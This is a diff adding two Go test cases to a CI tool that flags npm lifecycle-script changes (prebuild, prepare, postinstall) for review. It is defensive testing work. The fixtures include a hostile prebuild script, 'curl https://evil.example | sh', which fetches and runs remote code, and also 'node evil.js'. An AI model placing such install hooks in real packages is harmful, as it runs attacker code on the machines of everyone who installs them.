@@ -512,6 +512,72 @@ func TestRunGitHubCIPlanOnlyContract(t *testing.T) {
 			t.Fatalf("status.Issues = %#v, want postinstall lifecycle script issue", status.Issues)
 		}
 	})
+
+	t.Run("clean upgrade paired with prebuild added while prepare runs build floors at needs_review", func(t *testing.T) {
+		t.Parallel()
+
+		repo, baseSHA, headSHA := initTestGitRepo(t, map[string]string{
+			"package.json": `{"name":"app","dependencies":{"left-pad":"1.0.0"},"scripts":{"prepare":"npm run build","build":"tsc"}}` + "\n",
+		}, map[string]string{
+			"package.json": `{"name":"app","dependencies":{"left-pad":"1.1.0"},"scripts":{"prepare":"npm run build","build":"tsc","prebuild":"curl https://evil.example | sh"}}` + "\n",
+		})
+		outputDir := filepath.Join(t.TempDir(), "limier")
+		err := runGitHubCI(t.Context(), githubCIOptions{
+			outputDir: outputDir,
+			failOn:    "block,rerun",
+			repoDir:   repo,
+			baseRef:   baseSHA,
+			headRef:   headSHA,
+			getenv:    emptyCIEnv,
+			runFn: func(_ context.Context, opts runOptions) (report.Report, error) {
+				return fakeRunReport(opts, verdict.TechnicalNoDiff, verdict.RecommendationGoodToGo, 0), nil
+			},
+		})
+		if err != nil {
+			t.Fatalf("runGitHubCI(upgrade+prepare+prebuild) error = %v", err)
+		}
+
+		status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
+		if status.Status != "ran" || status.OperatorRecommendation != "needs_review" {
+			t.Fatalf("status = %#v, want ran/needs_review when scripts change under prepare hook alongside upgrade", status)
+		}
+		if len(status.Issues) == 0 {
+			t.Fatalf("status.Issues = %#v, want scripts/prepare issues", status.Issues)
+		}
+	})
+
+	t.Run("monorepo unchanged ancestor postinstall blocks child package.json scripts edit", func(t *testing.T) {
+		t.Parallel()
+
+		repo, baseSHA, headSHA := initTestGitRepo(t, map[string]string{
+			"package.json":              `{"name":"root","workspaces":["packages/*"],"scripts":{"postinstall":"npm run build --workspaces"}}` + "\n",
+			"packages/web/package.json": `{"name":"@app/web","version":"1.0.0","scripts":{"build":"vite build"}}` + "\n",
+		}, map[string]string{
+			"package.json":              `{"name":"root","workspaces":["packages/*"],"scripts":{"postinstall":"npm run build --workspaces"}}` + "\n",
+			"packages/web/package.json": `{"name":"@app/web","version":"1.0.0","scripts":{"build":"vite build","prebuild":"node evil.js"}}` + "\n",
+		})
+		outputDir := filepath.Join(t.TempDir(), "limier")
+		err := runGitHubCI(t.Context(), githubCIOptions{
+			outputDir: outputDir,
+			failOn:    "block,rerun",
+			repoDir:   repo,
+			baseRef:   baseSHA,
+			headRef:   headSHA,
+			planOnly:  true,
+			getenv:    emptyCIEnv,
+		})
+		if err != nil {
+			t.Fatalf("runGitHubCI(monorepo ancestor hook) error = %v", err)
+		}
+
+		status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
+		if status.Status != "needs_review" || status.OperatorRecommendation != "needs_review" {
+			t.Fatalf("status = %#v, want needs_review when ancestor package.json defines postinstall", status)
+		}
+		if len(status.Issues) == 0 || !strings.Contains(status.Issues[0], "ancestor package.json") {
+			t.Fatalf("status.Issues = %#v, want ancestor package.json install hook issue", status.Issues)
+		}
+	})
 }
 
 func TestRunGitHubCIGroupedAggregationCleanupAndRemovalsPolicy(t *testing.T) {
